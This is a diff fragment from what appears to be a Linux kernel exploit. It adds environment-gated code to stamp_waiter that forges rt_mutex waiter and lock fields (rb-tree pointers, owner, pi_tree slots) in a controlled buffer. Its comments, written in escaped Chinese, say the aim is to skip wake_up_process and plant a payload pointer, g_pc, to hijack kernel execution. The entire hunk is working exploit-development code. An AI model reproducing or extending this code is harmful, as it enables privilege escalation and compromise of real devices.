@@ -1878,6 +1878,19 @@ static void stamp_waiter(void)
      * zeroing it made wake_up_process(NULL) -> pi_lock fault. */
     *(uint64_t *)(buf + STAMP_OFF(0x20))    = g_task;
     }
+    if (getenv("G12_LM_SELF")) {  /* \u2605A215: \u5047\u9501\u653e\u5728\u7f13\u51b2\u8d77\u70b9(G12_FLOCK_SB=0x3c60) \u65f6\uff0c
+                                   * leftmost(\u5373 buf+0x18) \u5199\u6210 &waiter->tree_entry
+                                   * \u21d2 [9] \u91cc prerequeue_top_waiter == top_waiter \u21d2 **\u8df3\u8fc7 wake_up_process** */
+        *(uint64_t *)(buf + 0x18) = g_stack_base + 0x3ce0UL;
+        *(uint64_t *)(buf + 0x10) = 0;   /* lk+0x10 = waiters.rb_root  */
+        *(uint64_t *)(buf + 0x20) = 0;   /* lk+0x20 = owner            */
+    }
+    if (getenv("G12_PI_DUP")) {   /* \u2605A214: \u8bbe\u5907\u53ef\u80fd\u64e6\u7684\u662f pi_tree(waiter+0x18)\uff0c\u4e24\u5957\u69fd\u90fd\u5199\u540c\u4e00 payload */
+        *(uint64_t *)(buf + STAMP_OFF(0x18)) = g_pc;
+        *(uint64_t *)(buf + STAMP_OFF(0x20)) = g_right;
+        *(uint64_t *)(buf + STAMP_OFF(0x28)) = getenv("G12_LEFT_ABS")
+            ? (uint64_t)strtoull(getenv("G12_LEFT_ABS"), NULL, 0) : 0;
+    }
     *(uint64_t *)(buf + STAMP_OFF(W_LOCK))  = g_lock;
     /* ★2205：链擦除的是 **pi_tree**（waiter+0x18），不是 tree_entry（waiter+0x00）。
      *   pi_tree.__rb_parent_color = waiter+0x18
